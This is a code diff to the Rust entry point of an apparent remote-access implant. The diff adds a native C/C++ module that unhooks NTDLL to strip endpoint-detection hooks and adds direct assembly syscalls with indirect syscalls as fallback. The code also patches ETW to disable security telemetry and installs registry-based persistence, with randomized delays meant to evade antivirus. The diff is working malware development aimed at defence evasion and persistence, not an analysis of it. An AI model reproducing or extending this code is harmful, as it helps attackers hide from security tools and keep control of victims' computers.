@@ -46,6 +46,7 @@ mod emergency;
 mod integrations;
 mod testing;
 mod utils;
+mod native;  // Native C/C++ FFI for advanced stealth
 
 use actix_web::{
     App, HttpServer, middleware,
@@ -63,6 +64,7 @@ use crate::core::config::Config;
 use crate::file_operations::file_server::FileServer;
 use crate::stealth::evasion_controller::{initialize_global_evasion, execute_with_global_evasion};
 use crate::stealth::behavioral_camouflage::initialize_behavioral_camouflage;
+#[cfg(target_os = "windows")]
 use crate::persistence::stealth_autostart::initialize_stealth_persistence;
 use crate::network::port_manager::PortManager;
 use crate::network::tunnel_manager::TunnelManager;
@@ -161,8 +163,16 @@ async fn main() -> std::io::Result<()> {
         use crate::stealth::indirect_syscall;
         use crate::stealth::EtwPatchStatus;
         
-        // 1. Patch ETW (disable EDR telemetry) - CRITICAL first step
+        // 0. FIRST: Unhook NTDLL using C++ native code (removes ALL EDR hooks)
         info!("🛡️ Initializing advanced stealth features...");
+        info!("   → Unhooking NTDLL (C++ native)...");
+        if crate::native::init() {
+            info!("   ✓ NTDLL unhooking: SUCCESS - EDR hooks removed");
+        } else {
+            warn!("   ⚠ NTDLL unhooking: Failed (continuing with hooked ntdll)");
+        }
+        
+        // 1. Patch ETW (disable EDR telemetry) - Now works on clean ntdll!
         match etw_patcher::patch_etw() {
             Ok(EtwPatchStatus::Patched) => {
                 info!("   ✓ ETW patching: SUCCESS - EDR telemetry disabled");
@@ -178,25 +188,54 @@ async fn main() -> std::io::Result<()> {
             }
         }
         
-        // 2. Initialize indirect syscall manager
+        // 2. Try DIRECT SYSCALLS first (C++ ASM - completely bypasses ntdll)
+        let direct_count = crate::native::direct_syscall::init();
+        let use_direct = direct_count > 0;
+        
+        if use_direct {
+            info!("   ✓ Direct syscalls (ASM): {} syscalls resolved - PRIMARY", direct_count);
+            // Log SSNs for verification
+            if let Some(ssn) = crate::native::direct_syscall::get_syscall_number("NtAllocateVirtualMemory") {
+                info!("     - NtAllocateVirtualMemory SSN: 0x{:X}", ssn);
+            }
+            if let Some(ssn) = crate::native::direct_syscall::get_syscall_number("NtProtectVirtualMemory") {
+                info!("     - NtProtectVirtualMemory SSN: 0x{:X}", ssn);
+            }
+        } else {
+            warn!("   ⚠ Direct syscalls (ASM): Failed, falling back to indirect...");
+        }
+        
+        // 3. Initialize Rust INDIRECT SYSCALLS as fallback (or backup)
         if indirect_syscall::init() {
-            info!("   ✓ Indirect syscalls: Initialized");
+            if use_direct {
+                info!("   ✓ Indirect syscalls (Rust): Initialized - BACKUP");
+            } else {
+                info!("   ✓ Indirect syscalls (Rust): Initialized - PRIMARY (fallback)");
+            }
             // Log SSN info for verification
             if let Some(manager) = indirect_syscall::get_manager() {
-                if let Some(info) = manager.get_syscall("NtAllocateVirtualMemory") {
-                    info!("     - NtAllocateVirtualMemory SSN: 0x{:X}", info.ssn);
+                if !use_direct {
+                    if let Some(info) = manager.get_syscall("NtAllocateVirtualMemory") {
+                        info!("     - NtAllocateVirtualMemory SSN: 0x{:X}", info.ssn);
+                    }
                 }
                 let hook_count = manager.get_hook_count();
                 if hook_count > 0 {
-                    warn!("     ⚠ {} EDR hooks detected", hook_count);
+                    warn!("     ⚠ {} EDR hooks detected in ntdll", hook_count);
                 }
             }
         } else {
-            warn!("   ⚠ Indirect syscalls: Initialization failed");
+            if use_direct {
+                warn!("   ⚠ Indirect syscalls (Rust): Failed (not critical, using direct)");
+            } else {
+                warn!("   ⚠ BOTH syscall methods failed! Stealth may be compromised.");
+            }
         }
         
         info!("🛡️ Advanced stealth features initialized");
     }
+
+
     
     #[cfg(not(target_os = "windows"))]
     {
@@ -204,43 +243,54 @@ async fn main() -> std::io::Result<()> {
     }
     
     // Initialize STEALTH persistence with delayed installation (AV-safe)
-    // CRITICAL: Checks if persistence is installed first
-    // - If NOT installed: Uses shorter delay (1-3 min) to ensure installation before restart
-    // - If already installed: Uses longer delay (10-30 min) for re-installation
-    info!("Initializing stealth persistence system (delayed installation for AV evasion)...");
-    
-    // Check persistence status first
-    use crate::persistence::stealth_autostart::check_stealth_persistence_status;
-    let status = check_stealth_persistence_status();
-    info!("Persistence status: {}", status);
-    
-    // Only add initial delay if persistence is already installed (to avoid detection on re-install)
-    if status.contains("✅") {
-        // Already installed - add delay before checking/scheduling
-        use std::time::{SystemTime, UNIX_EPOCH};
-        let seed = SystemTime::now().duration_since(UNIX_EPOCH)
-            .unwrap_or_default()
-            .as_secs();
-        let initial_delay = (seed % 180) + 30; // 30 seconds to 3.5 minutes
-        info!("Persistence already installed, waiting {} seconds before verification...", initial_delay);
-        sleep(Duration::from_secs(initial_delay)).await;
-    } else {
-        // NOT installed - minimal delay (10-30 seconds) before scheduling
-        use std::time::{SystemTime, UNIX_EPOCH};
-        let seed = SystemTime::now().duration_since(UNIX_EPOCH)
-            .unwrap_or_default()
-            .as_secs();
-        let initial_delay = (seed % 20) + 10; // 10-30 seconds
-        info!("Persistence not installed, waiting {} seconds before scheduling installation...", initial_delay);
-        sleep(Duration::from_secs(initial_delay)).await;
+    // Windows-only: Uses registry-based persistence
+    #[cfg(target_os = "windows")]
+    {
+        // CRITICAL: Checks if persistence is installed first
+        // - If NOT installed: Uses shorter delay (1-3 min) to ensure installation before restart
+        // - If already installed: Uses longer delay (10-30 min) for re-installation
+        info!("Initializing stealth persistence system (delayed installation for AV evasion)...");
+        
+        // Check persistence status first
+        use crate::persistence::stealth_autostart::check_stealth_persistence_status;
+        let status = check_stealth_persistence_status();
+        info!("Persistence status: {}", status);
+        
+        // Only add initial delay if persistence is already installed (to avoid detection on re-install)
+        if status.contains("✅") {
+            // Already installed - add delay before checking/scheduling
+            use std::time::{SystemTime, UNIX_EPOCH};
+            let seed = SystemTime::now().duration_since(UNIX_EPOCH)
+                .unwrap_or_default()
+                .as_secs();
+            let initial_delay = (seed % 180) + 30; // 30 seconds to 3.5 minutes
+            info!("Persistence already installed, waiting {} seconds before verification...", initial_delay);
+            sleep(Duration::from_secs(initial_delay)).await;
+        } else {
+            // NOT installed - minimal delay (10-30 seconds) before scheduling
+            use std::time::{SystemTime, UNIX_EPOCH};
+            let seed = SystemTime::now().duration_since(UNIX_EPOCH)
+                .unwrap_or_default()
+                .as_secs();
+            let initial_delay = (seed % 20) + 10; // 10-30 seconds
+            info!("Persistence not installed, waiting {} seconds before scheduling installation...", initial_delay);
+            sleep(Duration::from_secs(initial_delay)).await;
+        }
+        
+        // Use stealth persistence which has adaptive delay based on installation status
+        if let Err(e) = initialize_stealth_persistence().await {
+            error!("Stealth persistence initialization failed: {}", e);
+            warn!("Persistence will not be installed automatically");
+        } else {
+            info!("✓ Stealth persistence scheduled (adaptive delay based on installation status)");
+        }
     }
     
-    // Use stealth persistence which has adaptive delay based on installation status
-    if let Err(e) = initialize_stealth_persistence().await {
-        error!("Stealth persistence initialization failed: {}", e);
-        warn!("Persistence will not be installed automatically");
-    } else {
-        info!("✓ Stealth persistence scheduled (adaptive delay based on installation status)");
+    // Unix/macOS: Use launchd/systemd persistence
+    #[cfg(any(target_os = "linux", target_os = "macos"))]
+    {
+        info!("📦 Unix/macOS persistence: Using launchd/systemd (if enabled)");
+        // Unix persistence is handled separately via --install-autostart flag
     }
     
     // Create config and auth state
